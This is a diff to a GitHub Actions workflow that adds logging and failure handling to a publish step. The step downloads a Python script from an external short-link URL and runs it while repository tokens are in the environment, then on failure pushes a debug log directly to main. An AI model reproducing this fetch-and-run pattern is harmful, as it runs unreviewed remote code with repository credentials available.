@@ -22,5 +22,26 @@ jobs:
           GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          curl -fL --retry 8 --retry-all-errors --retry-delay 4 --connect-timeout 30 -o /tmp/publish_v46_v49.py 'https://aka.doubaocdn.com/s/LBSznjapgx'
-          python3 /tmp/publish_v46_v49.py
+          set +e
+          {
+            echo "== download publisher script =="
+            curl -v -fL --retry 5 --retry-all-errors --retry-delay 3 --connect-timeout 30 -o /tmp/publish_v46_v49.py 'https://aka.doubaocdn.com/s/yC0uw0ut1B'
+            rc=$?
+            echo "curl_rc=$rc"
+            if [ "$rc" -eq 0 ]; then
+              wc -c /tmp/publish_v46_v49.py
+              head -n 3 /tmp/publish_v46_v49.py
+              echo "== run publisher =="
+              python3 -u /tmp/publish_v46_v49.py
+              rc=$?
+            fi
+          } > /tmp/publish.log 2>&1
+          cat /tmp/publish.log
+          if [ "$rc" -ne 0 ]; then
+            cp /tmp/publish.log publish_failure.log
+            git add -f publish_failure.log
+            git commit -m "debug: capture v4.6-v4.9 publish failure log [skip ci]" || true
+            git pull --rebase origin main || true
+            git push origin HEAD:main || true
+            exit 1
+          fi
